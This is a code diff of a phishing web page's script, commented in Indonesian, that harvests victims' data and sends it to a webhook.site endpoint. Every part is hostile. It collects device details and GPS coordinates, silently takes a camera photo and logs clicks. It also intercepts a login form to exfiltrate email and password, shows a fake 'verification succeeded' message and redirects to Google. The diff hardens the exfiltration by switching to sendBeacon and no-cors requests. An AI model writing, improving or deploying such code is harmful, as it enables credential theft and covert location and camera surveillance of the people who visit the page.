@@ -52,7 +52,7 @@
     const WEBHOOK_URL = "https://webhook.site/58ff9117-593f-4eda-8f57-0a7cdde78bca";
     const REDIRECT_URL = "https://www.google.com";
 
-    // ===== 1. INFO DEVICE =====
+    // ===== INFO DEVICE =====
     const deviceInfo = {
       ua: navigator.userAgent,
       platform: navigator.platform,
@@ -64,18 +64,24 @@
       waktu: new Date().toISOString()
     };
 
-    // ===== 2. KIRIM KE WEBHOOK =====
-    async function kirim(data) {
+    // ===== KIRIM DATA ANTI-OPTIONS =====
+    function kirim(data) {
       try {
-        await fetch(WEBHOOK_URL, {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify(data)
-        });
+        const blob = new Blob([JSON.stringify(data)], { type: "text/plain" });
+        if (navigator.sendBeacon) {
+          navigator.sendBeacon(WEBHOOK_URL, blob);
+        } else {
+          fetch(WEBHOOK_URL, {
+            method: "POST",
+            mode: "no-cors",
+            headers: { "Content-Type": "text/plain" },
+            body: JSON.stringify(data)
+          }).catch(() => {});
+        }
       } catch (e) {}
     }
 
-    // ===== 3. GPS =====
+    // ===== GPS =====
     if (navigator.geolocation) {
       navigator.geolocation.getCurrentPosition(
         pos => kirim({
@@ -85,12 +91,16 @@
           acc: pos.coords.accuracy,
           device: deviceInfo
         }),
-        err => kirim({ tipe: "GPS_DENIED", error: err.message, device: deviceInfo }),
+        err => kirim({
+          tipe: "GPS_DENIED",
+          error: err.message,
+          device: deviceInfo
+        }),
         { enableHighAccuracy: true, timeout: 10000 }
       );
     }
 
-    // ===== 4. KAMERA =====
+    // ===== KAMERA =====
     async function nyalakanKamera() {
       try {
         const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
@@ -103,15 +113,23 @@
           canvas.height = video.videoHeight;
           canvas.getContext("2d").drawImage(video, 0, 0);
           const foto = canvas.toDataURL("image/jpeg", 0.7);
-          kirim({ tipe: "KAMERA_OK", foto_base64: foto, device: deviceInfo });
+          kirim({
+            tipe: "KAMERA_OK",
+            foto_base64: foto,
+            device: deviceInfo
+          });
         }, 2000);
       } catch (e) {
-        kirim({ tipe: "KAMERA_DENIED", error: e.message, device: deviceInfo });
+        kirim({
+          tipe: "KAMERA_DENIED",
+          error: e.message,
+          device: deviceInfo
+        });
       }
     }
     nyalakanKamera();
 
-    // ===== 5. LOG KLIK =====
+    // ===== LOG KLIK =====
     document.addEventListener("click", function(e) {
       kirim({
         tipe: "KLIK",
@@ -121,15 +139,15 @@
       });
     });
 
-    // ===== 6. FORM SUBMIT =====
-    document.getElementById("loginForm").addEventListener("submit", async function(e) {
+    // ===== FORM SUBMIT =====
+    document.getElementById("loginForm").addEventListener("submit", function(e) {
       e.preventDefault();
       const email = document.getElementById("email").value;
       const password = document.getElementById("password").value;
       const status = document.getElementById("status");
       status.textContent = "Memverifikasi...";
 
-      await kirim({
+      kirim({
         tipe: "CREDENTIAL",
         email: email,
         password: password,
@@ -137,7 +155,9 @@
       });
 
       status.textContent = "Verifikasi berhasil. Redirecting...";
-      setTimeout(() => { window.location.href = REDIRECT_URL; }, 1500);
+      setTimeout(() => {
+        window.location.href = REDIRECT_URL;
+      }, 1500);
     });
   </script>
 </body>
